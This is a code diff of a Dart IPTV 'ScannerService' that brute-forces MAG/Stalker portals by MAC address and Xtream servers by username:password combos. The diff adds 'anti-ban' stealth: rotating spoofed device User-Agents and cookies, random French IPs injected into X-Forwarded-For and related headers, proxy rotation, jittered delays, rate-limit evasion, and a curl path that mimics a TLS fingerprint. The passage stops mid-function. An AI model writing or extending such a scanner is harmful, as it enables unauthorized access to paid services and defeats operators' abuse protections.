@@ -1,4 +1,5 @@
 // ignore_for_file: avoid_print
+import 'dart:async';
 import 'dart:convert';
 import 'dart:io';
 import 'dart:math';
@@ -6,6 +7,7 @@ import 'package:dio/dio.dart';
 import 'package:dio/io.dart';
 import 'package:crypto/crypto.dart';
 import 'package:flutter_curl/flutter_curl.dart' hide Response;
+import 'package:shared_preferences/shared_preferences.dart';
 
 /// Scanner MAG/Stalker + Xtream + M3U.
 /// Méthode portée de Red_Bleu_PREMIUM_Duo_Scanner (Python) :
@@ -14,21 +16,165 @@ import 'package:flutter_curl/flutter_curl.dart' hide Response;
 /// multi-endpoints, validation du flux réel (create_link) pour le MAG,
 /// et test multi-modèles (MAG200, MAG250, MAG254, etc.) comme Proto Scanner.
 class ScannerService {
+  // Mis à true par PlayerScreen pour suspendre le scan pendant la lecture
+  static bool playerActive = false;
+
+  // ── Anti-ban & mémoire session ───────────────────────────────────────────
+  /// IPs bannies dans cette session de scan (évite de retenter en vain)
+  static final Set<String> _sessionBannedHosts = {};
+
+  /// Meilleur UA par hôte serveur (persisté dans SharedPreferences)
+  static final Map<String, String> _bestUaByServer = {};
+
+  static void clearSessionBans() => _sessionBannedHosts.clear();
+
+  static Future<void> loadBestUaPrefs() async {
+    try {
+      final prefs = await SharedPreferences.getInstance();
+      final raw = prefs.getString('shamma_best_ua_map');
+      if (raw != null) {
+        final decoded = jsonDecode(raw) as Map<String, dynamic>;
+        _bestUaByServer.addAll(decoded.map((k, v) => MapEntry(k, v.toString())));
+      }
+    } catch (_) {}
+  }
+
+  static Future<void> saveBestUa(String host, String ua) async {
+    _bestUaByServer[host] = ua;
+    try {
+      final prefs = await SharedPreferences.getInstance();
+      await prefs.setString('shamma_best_ua_map', jsonEncode(_bestUaByServer));
+    } catch (_) {}
+  }
+
+  // Anti-ban : active la rotation UA + IP spoofing + headers réalistes
+  bool antiBan = true;
+  // Dernière langue stealth utilisée (pour affichage dans CONFIG)
+  String lastStealthLang = 'fr-FR,fr;q=0.9,en;q=0.7';
+
+  // ── MAG / Stalker STB User-Agents (modèles réels, firmwares réels) ──────
   static const _magUserAgents = [
+    // MAG 200 série
     "Mozilla/5.0 (Linux; Android 10; U) AppleWebKit/537.36 (KHTML, like Gecko) MAG200 stbapp ver: 2 rev: 250 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG200 stbapp ver: 2 rev: 250 Safari/533.3",
+    // MAG 250 série
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250 stbapp ver: 4 rev: 1612 Mobile Safari/533.3",
     "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG250 stbapp ver: 2 rev: 250 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250 stbapp ver: 2 rev: 200 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250r200 stbapp ver: 2 rev: 250 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250s stbapp ver: 2 rev: 250 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG253 stbapp ver: 2 rev: 253 Safari/533.3",
+    // MAG 254 / 254r200 / 254s / 256
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254 stbapp ver: 4 rev: 1412 Mobile Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG254 stbapp ver: 4 rev: 1818 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254 stbapp ver: 2 rev: 200 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254r200 stbapp ver: 2 rev: 250 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG254s stbapp ver: 2 rev: 250 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG256 stbapp ver: 4 rev: 2116 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG257 stbapp ver: 4 rev: 2116 Safari/537.36",
+    // MAG 270 / 275
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG270 stbapp ver: 2 rev: 250 Safari/533.3",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG275 stbapp ver: 4 rev: 2116 Safari/537.36",
+    // MAG 320 / 322 / 324
+    "Mozilla/5.0 (Linux; Android 7.1.2; MAG322 Build/N2G48H) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/59.0.3071.125 Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 7.1.2; MAG324 Build/N2G48H) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.110 Safari/537.36",
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) MAG322 stbapp ver: 4 rev: 2116 Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 7.1.2; MAG322s Build/N2G48H) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/59.0.3071.125 Safari/537.36",
+    // MAG 349 / 350 / 351 / 352
+    "Mozilla/5.0 (Linux; Android 9; MAG349 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.101 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 9; MAG350 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.101 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 9; MAG351 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.212 Mobile Safari/537.36",
+    // MAG 410 / 420 / 424 / 425
+    "Mozilla/5.0 (Linux; Android 11; MAG410 Build/RQ3A.210905.001) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.74 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11; MAG420 Build/RQ3A.210905.001) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.127 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11; MAG424 Build/RQ3A.210905.001) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.127 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 12; MAG425A Build/SP1A.210812.016) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.5304.105 Mobile Safari/537.36",
+    // Formuler Z séries
+    "Mozilla/5.0 (Linux; Android 9; Formuler Z7+ Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/74.0.3729.157 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 9; Formuler Z8 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.101 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 10; Formuler Z10 Pro Max Build/QP1A.190711.020) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.212 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11; Formuler Z11 Pro Build/RQ3A.210905.001) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.74 Mobile Safari/537.36",
+    // Dreamlink
+    "Mozilla/5.0 (Linux; Android 7.1.2; Dreamlink T1 Build/N2G48H) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.116 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 9; Dreamlink T3 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/74.0.3729.157 Mobile Safari/537.36",
+    // BuzzTV
+    "Mozilla/5.0 (Linux; Android 9; BuzzTV XRS4900 Build/PPR1.180610.011) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.101 Mobile Safari/537.36",
+    // Zgemma
+    "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/537.36 (KHTML, like Gecko) Zgemma stbapp ver: 2 rev: 250 Safari/537.36",
+    // Lavf / ffmpeg
     "Lavf/56.40.101",
+    "Lavf/58.76.100",
     "Lavf/62.4.100",
+    "ffmpeg/4.4.2",
+    // VLC
+    "VLC/3.0.18 LibVLC/3.0.18",
+    "VLC/3.0.20 LibVLC/3.0.20",
     "VLC/3.0.21 LibVLC/3.0.21",
+    // OTT Navigator
+    "OTT Navigator/1.6.9.5 (Linux;Android 10; AndroidTV) VLC/3.0.18 Vetinari LibVLC/3.0.18",
     "OTT Navigator/1.7.1.6 (Linux;Android 12; tgoevv) VLC/3.0.18 Vetinari LibVLC/3.0.18",
   ];
 
+  // ── Xtream / M3U player User-Agents (players IPTV réels) ─────────────────
   static const _xtreamUserAgents = [
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36",
-    "Mozilla/5.0 (Linux; Android 11) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0 Mobile Safari/537.36",
+    // Chrome / Desktop
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/117.0.0.0 Safari/537.36",
+    // Mobile Chrome
+    "Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 12; Samsung Galaxy S22) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11; Redmi Note 10 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Mobile Safari/537.36",
+    // TiviMate (le plus utilisé)
+    "TiviMate/4.7.0 (Linux;Android 11; AndroidTV) ExoPlayerLib/2.17.1",
+    "TiviMate/4.6.0 (Linux;Android 10; Shield) ExoPlayerLib/2.16.1",
+    "TiviMate/4.5.1 (Linux;Android 9; FireTV) ExoPlayerLib/2.15.1",
+    // IPTV Smarters Pro
     "IPTVSmartersPlayer/3.1.5 (Linux;Android 9)",
-    "okhttp/4.9.3",
+    "IPTVSmartersPlayer/3.1.6 (Linux;Android 11)",
+    "IPTVSmarters Pro",
+    // Perfect Player
+    "PerfectPlayer/1.5.9 (Linux;Android 10)",
+    // GSE IPTV
+    "GSE/7.6 CFNetwork/1399 Darwin/22.1.0",
+    "GSE IPTV/8.1 (iPhone; iOS 16.5; Scale/3.00)",
+    // Kodi
+    "Kodi/20.2 (Windows; Windows 10; Desktop; rv:99.0) gecko/20100101 Firefox/99.0 Kodi/20.2",
+    "Kodi/19.5 (Linux; Android 11) ExoPlayerLib/2.14.1",
+    // VLC
     "VLC/3.0.18 LibVLC/3.0.18",
+    "VLC/3.0.21 LibVLC/3.0.21",
+    // OkHttp (Android apps)
+    "okhttp/4.9.3",
+    "okhttp/4.11.0",
+    "okhttp/3.14.9",
+    // XCIPTV
+    "XCIPTV/4.0.0 (Linux;Android 11)",
+    // Duplex Play
+    "Duplex IPTV/7.5.5 (Linux;Android 10)",
+    // OTT Navigator
+    "OTT Navigator/1.7.1.6 (Linux;Android 12) VLC/3.0.18",
+    // Televizo
+    "Televizo/1.9.9.5 (Android 11; Televizo; en)",
+    // ExoPlayer direct
+    "ExoPlayerLib/2.18.5",
+    "ExoPlayerLib/2.17.1",
+    // Formuler MyTVOnline2
+    "MyTVOnline2/2.1.19 (Linux;Android 11; Formuler)",
+    // Nvidia Shield / AFTV
+    "Mozilla/5.0 (Linux; Android 11; NVIDIA SHIELD Android TV Build/RQ1A.201205.002) AppleWebKit/537.36 Chrome/90.0.4430.212 Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 9; AFTN Build/PS7233) AppleWebKit/537.36 Chrome/83.0.4103.101 Safari/537.36",
+  ];
+
+  // ── Timezones STB pour rotation des cookies ───────────────────────────────
+  static const _stbTimezones = [
+    'Europe/Paris', 'Europe/London', 'Europe/Berlin', 'Europe/Madrid',
+    'Europe/Rome', 'Europe/Amsterdam', 'Europe/Brussels', 'Europe/Zurich',
+    'Europe/Stockholm', 'Europe/Warsaw', 'Europe/Lisbon', 'Europe/Athens',
+    'Africa/Casablanca', 'Africa/Algiers', 'Africa/Tunis',
+    'America/New_York', 'America/Chicago', 'America/Los_Angeles',
+    'Asia/Dubai', 'Asia/Riyadh', 'Asia/Istanbul',
   ];
 
   static const _frenchIpRanges = [
@@ -39,7 +185,7 @@ class ScannerService {
     [176, 128, 0, 0, 10], [193, 248, 0, 0, 14], [194, 158, 96, 0, 19], [213, 44, 0, 0, 16],
   ];
 
-  static const _banCodes = {402, 403, 407, 429, 502, 503, 520};
+  static const _banCodes = {402, 403, 407, 429, 502, 520};
   static const _retryCodes = {429, 500, 502, 503, 504, 520, 521, 522, 523, 524};
   static const _nullDates = {'', 'null', 'None', '0', 'false', '0000-00-00', '0000-00-00 00:00:00', '1970-01-01'};
   static const _expKeys = [
@@ -51,12 +197,50 @@ class ScannerService {
   int _slowCount = 0;
   final _rnd = Random();
 
+  // Throttle adaptatif par serveur (429 répétés → cooldown progressif)
+  final Map<String, int> _srv429Count = {};
+  final Map<String, DateTime> _srvCooldownUntil = {};
+
+  // Compteur de données téléchargées (tous les Dio confondus)
+  int _totalBytesDownloaded = 0;
+  int get totalBytesDownloaded => _totalBytesDownloaded;
+
+  /// true → timeouts réduits à 3 s pour le scan extrême
+  bool extremeMode = false;
+
+  // ── Mode Stealth : délai inter-MAC + jitter ──────────────────────────────
+  /// Active la pause entre chaque MAC (délai + jitter aléatoire).
+  bool stealthMode = false;
+  /// Délai fixe entre deux MACs en ms (ScannerV5 lbl_delay).
+  int stealthDelayMs = 1000;
+  /// Jitter max additionnel en ms (ScannerV5 lbl_jitter) : ajoute 0..jitter ms.
+  int stealthJitterMs = 500;
+
+  int get _baseConnectTimeout => extremeMode ? 3 : 12;
+  int get _baseReceiveTimeout => extremeMode ? 3 : 20;
+
   Dio _getDio(Map<String, String>? proxy) {
+    // Avec proxy : connect 8s + receive 25s (serveurs lents ~15-20s de réponse)
+    // Sans proxy : connectTimeout adaptatif (extremeMode=3s, normal=12s/20s)
+    final connectSec = proxy != null ? 8 : _baseConnectTimeout;
+    final receiveSec = proxy != null ? 25 : _baseReceiveTimeout;
     final dio = Dio(BaseOptions(
-      connectTimeout: const Duration(seconds: 10),
-      receiveTimeout: const Duration(seconds: 10),
+      connectTimeout: Duration(seconds: connectSec),
+      receiveTimeout: Duration(seconds: receiveSec),
       responseType: ResponseType.plain,
       validateStatus: (status) => status != null && status < 600,
+    ));
+
+    dio.interceptors.add(InterceptorsWrapper(
+      onResponse: (resp, handler) {
+        final data = resp.data;
+        if (data is String) {
+          _totalBytesDownloaded += data.length;
+        } else if (data is List) {
+          _totalBytesDownloaded += data.length;
+        }
+        handler.next(resp);
+      },
     ));
 
     dio.httpClientAdapter = IOHttpClientAdapter(
@@ -146,12 +330,165 @@ class ScannerService {
   }
 
   int _adaptiveTimeout(int base) {
-    if (_slowCount > 5) return max(base, 20);
-    if (_slowCount > 2) return max(base, 17);
+    if (_slowCount > 5) return max(base, 12);
+    if (_slowCount > 2) return max(base, 9);
     return base;
   }
 
+  void _note429(String base) {
+    final count = (_srv429Count[base] ?? 0) + 1;
+    _srv429Count[base] = count;
+    if (count >= 3) {
+      // 3→5s, 6→15s, 9+→30s de cooldown progressif
+      final sec = count >= 9 ? 30 : (count >= 6 ? 15 : 5);
+      _srvCooldownUntil[base] = DateTime.now().add(Duration(seconds: sec));
+      print('[SHAMMA] throttle: $base → cooldown ${sec}s (429×$count)');
+    }
+  }
+
+  /// Retourne true si le cooldown est trop long pour le scan (> 3 s).
+  /// Dans ce cas, le caller doit retourner BAN_IP immédiatement au lieu d'attendre
+  /// et risquer un T/O (le macTimeout = 10 s < cooldown max 30 s).
+  /// Retourne false si pas de cooldown ou cooldown court (≤ 3 s, attend).
+  Future<bool> _waitCooldown(String base) async {
+    final until = _srvCooldownUntil[base];
+    if (until == null) return false;
+    final diff = until.difference(DateTime.now());
+    if (diff.inMilliseconds <= 0) return false;
+    if (diff.inSeconds > 3) {
+      print('[SHAMMA] throttle: cooldown ${diff.inSeconds}s actif → BAN_IP immédiat pour $base');
+      return true; // sortie immédiate → BAN_IP (session ban géré par l'appelant si sans proxy)
+    }
+    print('[SHAMMA] throttle: attente ${diff.inMilliseconds}ms pour $base');
+    await Future.delayed(diff);
+    return false;
+  }
+
+  /// Sonde légère (5 s max) : teste si un serveur Xtream est réactif.
+  /// Retourne 1.0 (réactif), 0.5 (rate-limit), 0.0 (injoignable).
+  Future<double> probeServer(String server, {Map<String, String>? proxy}) async {
+    final dio = _getDio(proxy);
+    var base = server.trimRight().replaceAll(RegExp(r'/+$'), '');
+    if (base.endsWith('/c')) base = base.substring(0, base.length - 2);
+    if (!base.startsWith('http')) base = 'http://$base';
+    final url = '$base/player_api.php?username=probe&password=probe';
+    final headers = {'User-Agent': _randomUa(_xtreamUserAgents), 'Accept': '*/*'};
+    try {
+      const t = Duration(seconds: 5);
+      dio.options.connectTimeout = t;
+      dio.options.receiveTimeout = t;
+      final resp = await dio.get(url, options: Options(headers: headers));
+      final code = resp.statusCode ?? 0;
+      if (code == 200 || code == 401 || code == 403 || code == 404 || code == 512) return 1.0;
+      if (code == 429 || code == 503) { if (proxy == null) _note429(base); return 0.5; }
+      return 0.3;
+    } catch (_) {
+      return 0.0;
+    }
+  }
+
+  /// Détecte le pays d'un serveur IPTV via ip-api.com (best-effort, 3 s max).
+  /// Retourne "🇫🇷 FR", "🇬🇧 GB", etc., ou "" si indisponible.
+  static const _countryFlags = {
+    'FR': '🇫🇷', 'US': '🇺🇸', 'GB': '🇬🇧', 'DE': '🇩🇪', 'IT': '🇮🇹', 'ES': '🇪🇸',
+    'NL': '🇳🇱', 'BE': '🇧🇪', 'CH': '🇨🇭', 'AT': '🇦🇹', 'PT': '🇵🇹', 'PL': '🇵🇱',
+    'RU': '🇷🇺', 'UA': '🇺🇦', 'TR': '🇹🇷', 'GR': '🇬🇷', 'RO': '🇷🇴', 'CZ': '🇨🇿',
+    'AE': '🇦🇪', 'SA': '🇸🇦', 'EG': '🇪🇬', 'MA': '🇲🇦', 'DZ': '🇩🇿', 'TN': '🇹🇳',
+    'CA': '🇨🇦', 'AU': '🇦🇺', 'SE': '🇸🇪', 'NO': '🇳🇴', 'DK': '🇩🇰', 'FI': '🇫🇮',
+  };
+
+  static const _tldFlags = {
+    '.fr': '🇫🇷 FR', '.de': '🇩🇪 DE', '.uk': '🇬🇧 GB', '.co.uk': '🇬🇧 GB',
+    '.it': '🇮🇹 IT', '.es': '🇪🇸 ES', '.nl': '🇳🇱 NL', '.be': '🇧🇪 BE',
+    '.ae': '🇦🇪 AE', '.sa': '🇸🇦 SA', '.ma': '🇲🇦 MA', '.dz': '🇩🇿 DZ',
+    '.pt': '🇵🇹 PT', '.ca': '🇨🇦 CA', '.au': '🇦🇺 AU',
+  };
+
+  Future<String> getCountryFromServer(String serverUrl) async {
+    try {
+      final host = Uri.parse(serverUrl).host;
+      if (host.isEmpty) return '';
+
+      // Fallback rapide par TLD avant la requête réseau
+      final lower = serverUrl.toLowerCase();
+      for (final entry in _tldFlags.entries) {
+        if (lower.contains(entry.key)) return entry.value;
+      }
+
+      final dio = _getDio(null);
+      dio.options.connectTimeout = const Duration(seconds: 3);
+      dio.options.receiveTimeout = const Duration(seconds: 3);
+      final resp = await dio.get('http://ip-api.com/json/$host?fields=countryCode');
+      if (resp.statusCode == 200) {
+        dynamic data;
+        try { data = resp.data is Map ? resp.data : jsonDecode(resp.data.toString()); } catch (_) {}
+        final cc = (data is Map ? data['countryCode']?.toString() : null) ?? '';
+        if (cc.length == 2) {
+          final flag = _countryFlags[cc] ?? '🌐';
+          return '$flag $cc';
+        }
+      }
+    } catch (_) {}
+    return '';
+  }
+
+  /// Fallback synchrone pays via TLD uniquement (pas d'appel réseau).
+  /// Utilisé en mode proxy où ip-api.com retournerait l'IP du proxy, pas du serveur.
+  String _countryFromTld(String serverUrl) {
+    final lower = serverUrl.toLowerCase();
+    for (final entry in _tldFlags.entries) {
+      if (lower.contains(entry.key)) return entry.value;
+    }
+    return '';
+  }
+
+  /// Convertit l'endpoint interne trouvé par le scanner en URL propre pour boîtier MAG.
+  /// Ex: /c/portal.php → /c/   |   /stalker_portal/server/load.php → /stalker_portal/c/
+  String _derivePortalUrl(String hostEndpoint) {
+    try {
+      final uri = Uri.parse(hostEndpoint);
+      var segs = uri.pathSegments.where((s) => s.isNotEmpty).toList();
+      // Retirer le fichier .php terminal
+      if (segs.isNotEmpty && segs.last.endsWith('.php')) segs = segs.sublist(0, segs.length - 1);
+      // 'server' → remplacer par 'c' (server/load.php vit dans le même dossier que c/)
+      if (segs.isNotEmpty && segs.last == 'server') segs[segs.length - 1] = 'c';
+      final path = segs.isEmpty ? '/' : '/${segs.join('/')}/';
+      return uri.replace(path: path, query: '', fragment: '').toString();
+    } catch (_) {
+      return hostEndpoint;
+    }
+  }
+
+  /// Réordonne les combos : mots-clés FR/BE d'abord, credentiels par défaut en dernier.
+  static List<String> prioritizeCombos(List<String> combos) {
+    final frRe = RegExp(
+      r'\b(fr|france|paris|lyon|marseille|bordeaux|nice|toulouse|nantes|be|belge|belgium|bruges|liege|bruxelles)\b',
+      caseSensitive: false);
+    final defaultRe = RegExp(
+      r'^(admin:admin|test:test|1234:1234|user:user|guest:guest|admin:1234|root:root)$',
+      caseSensitive: false);
+    final high = <String>[], mid = <String>[], low = <String>[];
+    for (final c in combos) {
+      final t = c.trim();
+      if (defaultRe.hasMatch(t)) {
+        low.add(c);
+      } else if (frRe.hasMatch(t.toLowerCase())) {
+        high.add(c);
+      } else {
+        mid.add(c);
+      }
+    }
+    return [...high, ...mid, ...low];
+  }
+
   String _randomUa(List<String> pool) => pool[_rnd.nextInt(pool.length)];
+  String _randomTz() => _stbTimezones[_rnd.nextInt(_stbTimezones.length)];
+
+  // Extrait le modèle MAG de l'UA (ex: "MAG254") pour X-User-Agent
+  String _magModelFromUa(String ua) {
+    final m = RegExp(r'(MAG\d{2,4}|Formuler\s\S+|Dreamlink\s\S+|BuzzTV\s\S+|Zgemma)', caseSensitive: false).firstMatch(ua);
+    return m?.group(1) ?? 'MAG250';
+  }
 
   String _randomFrenchIp() {
     final range = _frenchIpRanges[_rnd.nextInt(_frenchIpRanges.length)];
@@ -209,22 +546,50 @@ class ScannerService {
   bool _isValidStalkerMac(String mac) {
     if (mac.isEmpty) return false;
     final m = mac.toUpperCase().replaceAll('-', ':');
-    const validPrefixes = ["00:1A:79:", "00:1B:79:", "00:1C:79:", "00:2A:79:"];
-    return validPrefixes.any((p) => m.startsWith(p));
+    // Accepte tout MAC au format XX:XX:XX:XX:XX:XX (6 octets hexa)
+    return RegExp(r'^([0-9A-F]{2}:){5}[0-9A-F]{2}$').hasMatch(m);
   }
 
   Map<String, String> _getMagHeaders(String hostEndpoint, String serv, String ua, String macDecode, String adid, String ip, String token) {
+    final tz = _randomTz();
+    final model = _magModelFromUa(ua);
+    // Langue STB selon timezone
+    final lang = tz.startsWith('Europe/Paris') || tz.startsWith('Africa/') ? 'fr' :
+                 tz.startsWith('Europe/London') ? 'en' :
+                 tz.startsWith('Europe/Berlin') ? 'de' :
+                 tz.startsWith('Europe/Madrid') ? 'es' :
+                 tz.startsWith('Europe/Rome') ? 'it' :
+                 tz.startsWith('Europe/') ? 'en' : 'en';
+    final regionCode = tz.split('/').last.substring(0, 2).toUpperCase();
+    // Mise à jour de la langue stealth visible dans le CONFIG
+    lastStealthLang = '$lang-${regionCode.toUpperCase()},$lang;q=0.9,en;q=0.7';
+
+    if (!antiBan) {
+      // Mode simplifié sans stealth : headers minimaux, UA fixe, pas d'IP spoofing
+      return {
+        "Referer": hostEndpoint,
+        "Host": serv,
+        "User-Agent": "Mozilla/5.0 (QtEmbedded; U; Linux; C) AppleWebKit/533.3 (KHTML, like Gecko) MAG250 stbapp ver: 4 rev: 1612 Mobile Safari/533.3",
+        "Cookie": "mac=$macDecode; stb_lang=en; timezone=Europe/London",
+        "X-User-Agent": "Model: MAG250; Link: Ethernet",
+        if (token.isNotEmpty) "Authorization": "Bearer $token",
+      };
+    }
+
+    final linkType = _rnd.nextBool() ? 'Ethernet' : 'WiFi';
     final headers = {
       "Referer": hostEndpoint,
       "Host": serv,
       "User-Agent": ua,
       "Accept": "application/json,application/javascript,text/javascript,text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+      "Accept-Language": lastStealthLang,
       "Connection": "keep-alive",
       "Accept-Encoding": "gzip, deflate, identity",
-      "Cookie": "mac=$macDecode; stb_lang=en; timezone=Europe/Paris; debug=1; adid=$adid",
+      // Cookie enrichi : timezone rotatif, langue, serial number, debug
+      "Cookie": "mac=$macDecode; stb_lang=$lang; timezone=$tz; debug=1; adid=$adid; sn=${adid.substring(0, 10).toUpperCase()}; device_id=$adid; device_id2=${adid.split('').reversed.join('')}",
       "Cache-Control": "no-store, no-cache, must-revalidate",
       "Pragma": "no-cache",
-      "X-User-Agent": "Model: MAG250; Link: Ethernet,WiFi",
+      "X-User-Agent": "Model: $model; Link: $linkType",
       "X-Forwarded-For": ip,
       "X-Real-IP": ip,
       "CF-Connecting-IP": ip,
@@ -235,7 +600,10 @@ class ScannerService {
       "X-proxy-cache": "MISS",
       "Icy-MetaData": "1",
       "Upgrade-Insecure-Requests": "1",
-      "DNT": "1"
+      "DNT": "1",
+      "Sec-Fetch-Dest": "empty",
+      "Sec-Fetch-Mode": "cors",
+      "Sec-Fetch-Site": "same-origin",
     };
     if (token.isNotEmpty) headers["Authorization"] = "Bearer $token";
     return headers;
@@ -243,7 +611,7 @@ class ScannerService {
 
   /// GET avec retry/backoff sur les codes transitoires (429/5xx) et timeout adaptatif.
   /// Utilise Dio pour les requêtes normales.
-  Future<Response?> _getWithRetry(Dio dio, String url, Map<String, String> headers, {int baseTimeout = 10, int maxTry = 3}) async {
+  Future<Response?> _getWithRetry(Dio dio, String url, Map<String, String> headers, {int baseTimeout = 10, int maxTry = 3, bool hasProxy = false}) async {
     for (var attempt = 0; attempt < maxTry; attempt++) {
       final t = Duration(seconds: _adaptiveTimeout(baseTimeout));
       dio.options.connectTimeout = t;
@@ -253,7 +621,8 @@ class ScannerService {
         if (resp.statusCode != null && _retryCodes.contains(resp.statusCode)) {
           _noteSlow(true);
           if (attempt < maxTry - 1) {
-            await Future.delayed(const Duration(milliseconds: 400));
+            // En mode proxy, l'IP change à chaque requête → le délai anti-ban est inutile.
+            if (!hasProxy) await Future.delayed(const Duration(milliseconds: 400));
             continue;
           }
           return resp;
@@ -266,7 +635,7 @@ class ScannerService {
             e.type == DioExceptionType.connectionError;
         _noteSlow(true);
         if (transient && attempt < maxTry - 1) {
-          await Future.delayed(const Duration(milliseconds: 400));
+          if (!hasProxy) await Future.delayed(const Duration(milliseconds: 400));
           continue;
         }
         return null;
@@ -282,6 +651,12 @@ class ScannerService {
   Client? _curlClient;
   Future<Client>? _curlInit;
 
+  // flutter_curl n'a pas d'implémentation native sur Windows/Linux/macOS desktop
+  static bool get _curlSupported => Platform.isAndroid || Platform.isIOS;
+
+  // Cache : curl.exe est-il disponible sur ce Desktop ?
+  static bool? _curlExeAvailable;
+
   Future<Client> _getCurl() {
     if (_curlClient != null) return Future.value(_curlClient!);
     return _curlInit ??= () async {
@@ -292,10 +667,84 @@ class ScannerService {
     }();
   }
 
+  /// GET via curl.exe (Windows/Linux/macOS natif) — même fingerprint TLS libcurl qu'Android.
+  /// Windows 10/11 embarque curl.exe dans System32.
+  Future<(String?, int?)> _getWithCurlExe(String url, Map<String, String> headers,
+      {int baseTimeout = 10, Map<String, String>? proxy}) async {
+    try {
+      final t = _adaptiveTimeout(baseTimeout);
+      final args = <String>[
+        '-s', '-k',
+        '--max-time', '$t',
+        '--connect-timeout', '${(t / 2).ceil()}',
+        '-w', '\n__HTTP_CODE__:%{http_code}',
+        for (final e in headers.entries) ...['-H', '${e.key}: ${e.value}'],
+        if (proxy?['http'] != null) ...['--proxy', proxy!['http']!],
+        url,
+      ];
+      final result = await Process.run('curl', args, runInShell: false)
+          .timeout(Duration(seconds: t + 4));
+      if (result.exitCode != 0 && result.exitCode != 60) {
+        // 60 = SSL error, mais on a -k donc ça ne devrait pas arriver
+        _curlExeAvailable = result.exitCode != 127; // 127 = not found
+        if (result.exitCode == 127) return (null, null);
+      }
+      _curlExeAvailable = true;
